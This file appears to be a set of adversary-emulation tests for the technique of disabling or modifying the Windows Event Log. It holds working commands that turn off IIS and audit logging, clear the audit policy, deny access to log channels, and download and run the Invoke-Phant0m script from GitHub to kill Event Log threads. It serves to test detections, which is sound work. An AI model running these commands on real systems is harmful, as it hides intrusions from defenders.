@@ -1,0 +1,67 @@
+{
+  "ID": "T1685.001",
+  "Title": "Disable or Modify Tools: Disable or Modify Windows Event Log",
+  "Description": "Adversaries disable, modify, or restrict access to the Windows Event Log service or specific log channels to prevent their activity from being recorded or to block defenders from viewing existing logs.",
+  "atomic_tests": [
+    {
+      "title": "Disable Windows IIS HTTP Logging",
+      "auto_generated_guid": "69435dcf-c66f-4ec0-a8b1-82beb76b34db",
+      "description": "Uses appcmd.exe to disable HTTP logging for an IIS website.",
+      "command": "C:\\Windows\\System32\\inetsrv\\appcmd.exe set config \"#{website_name}\" /section:httplogging /dontLog:true\n"
+    },
+    {
+      "title": "Disable Windows IIS HTTP Logging via PowerShell",
+      "auto_generated_guid": "a957fb0f-1e85-49b2-a211-413366784b1e",
+      "description": "Uses Set-WebConfigurationProperty to disable HTTP logging for an IIS website via PowerShell.",
+      "command": "set-WebConfigurationProperty -PSPath \"IIS:\\Sites\\#{website_name}\\\" -filter \"system.webServer/httpLogging\" -name dontLog -value $true\n"
+    },
+    {
+      "title": "Kill Event Log Service Threads",
+      "auto_generated_guid": "41ac52ba-5d5e-40c0-b267-573ed90489bd",
+      "description": "Downloads and runs Invoke-Phant0m to kill the Windows Event Log service's worker threads, halting log collection.",
+      "command": "Set-ExecutionPolicy -Scope CurrentUser -ExecutionPolicy RemoteSigned -ErrorAction Ignore\n$url = \"https://raw.githubusercontent.com/hlldz/Invoke-Phant0m/f1396c411a867e1b471ef80c5c534466103440e0/Invoke-Phant0m.ps1\"\n$output = \"$env:TEMP\\Invoke-Phant0m.ps1\"\n$wc = New-Object System.Net.WebClient\n$wc.DownloadFile($url, $output)\ncd $env:TEMP\nImport-Module .\\Invoke-Phant0m.ps1\nInvoke-Phant0m\n"
+    },
+    {
+      "title": "Impair Windows Audit Log Policy",
+      "auto_generated_guid": "5102a3a7-e2d7-4129-9e45-f483f2e0eea8",
+      "description": "Uses auditpol to disable success and failure auditing for Account Logon, Logon/Logoff, and Detailed Tracking categories, suppressing related event log telemetry.",
+      "command": "auditpol /set /category:\"Account Logon\" /success:disable /failure:disable\nauditpol /set /category:\"Logon/Logoff\" /success:disable /failure:disable\nauditpol /set /category:\"Detailed Tracking\" /success:disable\n"
+    },
+    {
+      "title": "Clear Windows Audit Policy Config",
+      "auto_generated_guid": "913c0e4e-4b37-4b78-ad0b-90e7b25010f6",
+      "description": "Uses auditpol to clear and remove the entire audit policy configuration, stopping audit events from being recorded to the security log.",
+      "command": "auditpol /clear /y\nauditpol /remove /allusers\n"
+    },
+    {
+      "title": "Disable Event Logging with wevtutil",
+      "auto_generated_guid": "b26a3340-dad7-4360-9176-706269c74103",
+      "description": "Uses wevtutil sl with /e:false to disable a specified Windows event log channel.",
+      "command": "wevtutil sl \"#{log_name}\" /e:false\n"
+    },
+    {
+      "title": "Makes Eventlog blind with Phant0m",
+      "auto_generated_guid": "3ddf3d03-f5d6-462a-ad76-2c5ff7b6d741",
+      "description": "Runs the Phant0m executable to disable the Windows Event Log service.",
+      "command": "\"#{file_name}\"\n"
+    },
+    {
+      "title": "Modify Event Log Channel Access Permissions via Registry - PowerShell",
+      "auto_generated_guid": "8e81d090-0cd6-4d46-863c-eec11311298f",
+      "description": "Sets the ChannelAccess registry value's SDDL string to deny access and restarts the EventLog service, blocking visibility into a specific event log channel.",
+      "command": "Set-ItemProperty -Path #{ChannelPath} -Name \"ChannelAccess\" -Value \"O:SYG:SYD:(D;;0x1;;;WD)\"\nRestart-Service -Name EventLog -Force -ErrorAction Ignore "
+    },
+    {
+      "title": "Modify Event Log Channel Access Permissions via Registry 2 - PowerShell",
+      "auto_generated_guid": "85e6eff8-3ed4-4e03-ae50-aa6a404898a5",
+      "description": "Creates a registry key and sets the ChannelAccess SDDL string to deny access, then restarts the EventLog service to block visibility into a specific event log channel.",
+      "command": "New-Item -Path #{ChannelPath} -Force\nSet-ItemProperty -Path #{ChannelPath} -Name \"ChannelAccess\" -Value \"O:SYG:SYD:(D;;0x1;;;WD)\"\nRestart-Service -Name EventLog -Force -ErrorAction Ignore"
+    },
+    {
+      "title": "Modify Event Log Access Permissions via Registry - PowerShell",
+      "auto_generated_guid": "a0cb81f8-44d0-4ac4-a8f3-c5c7f43a12c1",
+      "description": "Sets the CustomSD registry value's SDDL string to deny access, restricting visibility into a Windows Event Log service channel.",
+      "command": "Set-ItemProperty -Path #{CustomSDPath} -Name \"CustomSD\" -Value \"O:SYG:SYD:(D;;0x1;;;WD)\""
+    }
+  ]
+}
